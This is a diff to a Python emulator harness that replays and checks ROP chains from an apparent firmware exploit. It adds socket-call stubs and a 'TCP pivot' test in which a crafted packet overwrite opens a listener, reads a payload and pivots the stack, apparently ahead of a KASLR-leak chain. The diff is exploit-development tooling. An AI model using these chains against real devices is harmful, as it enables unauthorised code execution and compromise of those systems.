@@ -139,7 +139,7 @@ class ChainReplayer:
                 except UcError:
                     pass
 
-    def run_chain(self, chain_bytes, base_addr, label='chain'):
+    def run_chain(self, chain_bytes, base_addr, label='chain', start_rsp=None):
         """Execute a chain and return ReplayResult."""
         mu = self._setup_emu()
         result = ReplayResult()
@@ -164,10 +164,9 @@ class ChainReplayer:
         self._map_region(conn_fd_addr, 8)
         mu.mem_write(conn_fd_addr, struct.pack('<Q', 42))
 
-        # The wrap() header is a pivot frame: [+0x38]=new_rsp pointing to +0x48.
-        # The real chain starts at +0x50 (after the dummy qw at +0x48).
-        # Skip the header and start RSP at the first gadget.
-        chain_start = base_addr + 0x50
+        # Default: wrap() header has [+0x38]=new_rsp → +0x48, chain at +0x50.
+        # start_rsp overrides for non-wrap() chains (e.g. TCP pivot).
+        chain_start = start_rsp if start_rsp is not None else base_addr + 0x50
         mu.reg_write(UC_X86_REG_RSP, chain_start)
         mu.reg_write(UC_X86_REG_RBP, 0)
 
@@ -374,6 +373,27 @@ class ChainReplayer:
                     rdi = uc.reg_read(UC_X86_REG_RDI)
                     result.notifications.append(rdi)
                     uc.reg_write(UC_X86_REG_RAX, 0)
+                elif name == 'plt_socketex':
+                    r8 = uc.reg_read(UC_X86_REG_R8)
+                    if r8 != 0 and r8 > 0xFFFF:
+                        _warn(f'socketex: R8(flags)=0x{r8:x} not zero — garbage flags')
+                    fd = _alloc_fd()
+                    uc.reg_write(UC_X86_REG_RAX, fd)
+                    result.plt_calls.append(name)
+                elif name == 'plt_accept':
+                    _check_known_fd('accept', 'fd', uc.reg_read(UC_X86_REG_RDI))
+                    fd = _alloc_fd()
+                    uc.reg_write(UC_X86_REG_RAX, fd)
+                    result.plt_calls.append(name)
+                elif name in ('plt_bind', 'plt_listen', 'plt_ioctl'):
+                    _check_known_fd(name, 'fd', uc.reg_read(UC_X86_REG_RDI))
+                    uc.reg_write(UC_X86_REG_RAX, 0)
+                    result.plt_calls.append(name)
+                elif name == 'plt_read':
+                    _check_known_fd('read', 'fd', uc.reg_read(UC_X86_REG_RDI))
+                    nbytes = uc.reg_read(UC_X86_REG_RDX)
+                    uc.reg_write(UC_X86_REG_RAX, nbytes)
+                    result.plt_calls.append(name)
                 elif name == 'plt_memcpy':
                     dst = uc.reg_read(UC_X86_REG_RDI)
                     src = uc.reg_read(UC_X86_REG_RSI)
@@ -484,6 +504,46 @@ def test_firmware(fw, verbose=False):
                 print(f'      WARN {chain_name}: {w}')
             all_warnings.extend(result.arg_warnings)
 
+    # Test 0: TCP pivot chain (socketex → bind → listen → accept → read → pivot)
+    import exploit as _exploit
+    _exploit._load_exploit_offsets(fw)
+    lc = get_fw(LC_GADGETS, fw)
+    has_pop_rdx = lc.get('pop_rdx') is not None
+    if not has_pop_rdx:
+        print(f'    SKIP tcp_pivot (no pop_rdx — 4.xx/5.xx use mov_rdx_rsi fallback)')
+    else:
+        DS_OFF = 0x300
+        cid = b'\x00\x01\x00\x01' + b'\x00' * 10
+        iaid = struct.pack('>I', 1)
+        pivot_pkt = _exploit.craft_rop_overwrite(
+            N_BASE, LC_BASE, LK_BASE, 0, 236, 244,
+            b'\xaa\xbb\xcc', cid, iaid)
+        rop_start = BUF + DS_OFF + 0x214
+        result0 = replayer.run_chain(pivot_pkt, BUF, 'tcp_pivot',
+                                      start_rsp=rop_start + 8)
+        # Chain ends with pivot into BUF (where KASLR leak would be loaded via read)
+        # — expected memory fault since no payload is loaded there
+        pivot_fault = (result0.error and 'memory fault' in result0.error and
+                       result0.steps > 20)
+        expected_calls = {'plt_socketex', 'plt_ioctl', 'plt_bind', 'plt_listen',
+                          'plt_accept', 'plt_read'}
+        missing = expected_calls - set(result0.plt_calls)
+        if missing:
+            result0.arg_warnings.append(f'missing PLT calls: {missing}')
+        if result0.error and not pivot_fault:
+            print(f'    FAIL tcp_pivot: {result0.error}')
+            print(f'         RIP=0x{result0.last_rip:x} RSP=0x{result0.last_rsp:x}')
+            failed += 1
+        else:
+            status = 'PASS' if not pivot_fault else 'PASS (pivot to empty payload — expected)'
+            print(f'    {status} tcp_pivot: {result0.steps} steps, '
+                  f'{len(result0.plt_calls)} PLT calls')
+            _report_warnings(result0, 'tcp_pivot')
+            if missing:
+                failed += 1
+            else:
+                passed += 1
+
     # Test 1: KASLR leak chain
     from kaslr_leak import build_kaslr_leak
     chain = build_kaslr_leak(N_BASE, LC_BASE, LK_BASE, BUF + 0x50, CONN_FD, PAYLOAD_DEST)
@@ -590,6 +650,9 @@ def main():
     for fw in versions:
         if fw not in SCENET:
             print(f'\n  {fw}: no SCENET offsets, skipping')
+            continue
+        if fw not in LC_GADGETS:
+            print(f'\n  {fw}: no LC_GADGETS offsets, skipping')
             continue
         result = test_firmware(fw, verbose=('-v' in sys.argv))
         if result is not None:
